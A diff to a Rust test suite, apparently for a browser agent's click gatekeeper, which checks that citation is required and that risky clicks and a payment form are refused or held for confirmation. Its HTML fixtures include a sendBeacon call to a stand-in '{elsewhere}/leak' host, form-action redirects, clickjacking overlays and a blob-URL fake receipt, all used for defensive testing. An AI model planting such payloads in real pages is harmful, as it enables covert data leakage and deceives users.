@@ -442,6 +442,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
     let html = format!(
         r#"<form method="post" action="/saved">Refundable until one week before arrival<input type="number" aria-label="Deadline" aria-valuenow="7"><select aria-label="Policy" name="policy" aria-checked="false"><option value="strict">Strict</option></select><button>Save</button><button formaction="https://elsewhere.example">Redirect</button></form>
         <form method="post" action="/framed"><button onmouseenter="navigator.sendBeacon('{elsewhere}/leak'); this.formAction='https://elsewhere.example'"><iframe srcdoc="<style>*{{margin:0;width:100%;height:100%}}</style><form action='/other'><button></button></form>"></iframe>Framed</button></form>
+        <form onsubmit="location.href = URL.createObjectURL(new Blob(['Paid'], {{type: 'text/html'}})); return false"><button>Receipt</button></form>
         <form method="post" action="?refund=none"><button>Query</button></form>
         <form><button aria-disabled="true">Off</button></form><form><button>Busy</button><button>Stopped</button><button>Slow</button></form>
         <div style="position:relative;width:200px;height:50px"><form><button style="width:200px;height:50px">Under</button></form><div style="position:absolute;inset:0">Terms changed</div></div>
@@ -459,9 +460,11 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         document.title = [click(true), sent, click(false), sent].join();</script>"#,
         include_str!("../reader.js")
     );
+    let pay = r#"<meta charset="utf-8"><form method="post"><input name="payee" value="vendor-12"><input name="purpose" value="repair"><input name="usd_cents" value="8000"><input name="payments" value="1"><button>Pay</button></form>"#;
     let port = super::serve(vec![
         ("/review".into(), html.into_bytes()),
         ("/late".into(), late.into_bytes()),
+        ("/pay".into(), pay.as_bytes().to_vec()),
         ("/saved".into(), b"Saved".to_vec()),
         ("/framed".into(), b"Framed".to_vec()),
     ]);
@@ -522,6 +525,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         ("Stopped", "gatekeeper_denied", "r123456789ab9"),
         ("Slow", "deadline", "r123456789ab8"),
         ("Framed", "", "r123456789abe"),
+        ("Receipt", "outcome_unknown", "r123456789ab7"),
         ("Save", "", "r123456789abc"),
     ] {
         let page = host.look("observe", id, json!({})).await;
@@ -564,9 +568,15 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         let code = result.as_ref().err().map_or("", |f| f.code.as_str());
         assert_eq!(code, refused, "{name}: {result:?}");
         host.owner.0.lock().unwrap().later_owner.clear();
-        if name == "Framed" {
+        if name == "Framed" || name == "Receipt" {
             let page = host.look("observe", id, json!({})).await;
-            assert!(page["url"].as_str().unwrap().ends_with("/framed"), "{page}");
+            let url = page["url"].as_str().unwrap();
+            if name == "Receipt" {
+                assert_eq!(url, "about:blank");
+                assert_eq!(audit["step_records"][0]["dispatch"], "unknown", "{audit:?}");
+            } else {
+                assert!(url.ends_with("/framed"), "{page}");
+            }
             let back = json!({"url": format!("{site}/review")});
             host.agent("goto", id, back, None).await.0.unwrap();
         } else if refused.is_empty() {
@@ -581,6 +591,16 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
     }
     let leaked = leaked.lock().unwrap().clone();
     assert!(leaked.is_empty(), "{leaked:?}");
+    // A payment form needs the chief's message cited too.
+    let pay = json!({"url": format!("{site}/pay")});
+    let page = host.look("goto", id, pay).await;
+    let click = act(&format!("click {}", find(&page, "button", "Pay")));
+    let both = format!("{cite}:!room:test/$ask");
+    for (cite, code) in [(&cite, "bad_arguments"), (&both, "confirm_needed")] {
+        let citing = host.agent_citing(Some(cite));
+        let paused = host.run(citing, "do", id, click.clone(), None).await;
+        assert_eq!(paused.0.unwrap_err().code, code);
+    }
     let late = json!({"url": format!("{site}/late")});
     let page = host.look("goto", id, late).await;
     assert_eq!(page["title"], "true,1,false,1", "{page}");
